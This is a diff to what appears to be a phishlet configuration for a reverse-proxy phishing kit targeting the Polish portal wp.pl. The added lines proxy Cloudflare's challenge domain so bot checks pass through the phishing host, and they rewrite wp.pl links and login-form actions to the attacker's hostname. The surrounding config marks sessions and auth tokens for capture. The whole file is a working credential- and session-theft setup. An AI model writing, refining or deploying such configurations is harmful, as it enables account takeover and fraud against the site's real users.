@@ -6,10 +6,12 @@ proxy_hosts:
   - {phish_sub: '', orig_sub: '', domain: 'wp.pl', session: true, is_landing: true}
   - {phish_sub: 'profil', orig_sub: 'profil', domain: 'wp.pl', session: true, is_landing: false}
   - {phish_sub: 'poczta', orig_sub: 'poczta', domain: 'wp.pl', session: false, is_landing: false}
+  - {phish_sub: 'challenges', orig_sub: 'challenges', domain: 'cloudflare.com', session: false, is_landing: false}
 
 sub_filters:
-  - {triggers_on: 'wp.pl', orig_sub: '', domain: 'wp.pl', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
-  - {triggers_on: 'wp.pl', orig_sub: 'profil', domain: 'wp.pl', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
+  - {triggers_on: 'wp.pl', orig_sub: '', domain: 'wp.pl', search: 'https://wp.pl', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
+  - {triggers_on: 'wp.pl', orig_sub: '', domain: 'wp.pl', search: 'action="https://wp.pl', replace: 'action="https://{hostname}', mimes: ['text/html']}
+  - {triggers_on: 'wp.pl', orig_sub: 'challenges', domain: 'cloudflare.com', search: 'challenges.cloudflare.com', replace: 'challenges.{hostname}', mimes: ['text/html', 'application/javascript']}
 
 auth_tokens:
   - domain: '.wp.pl'
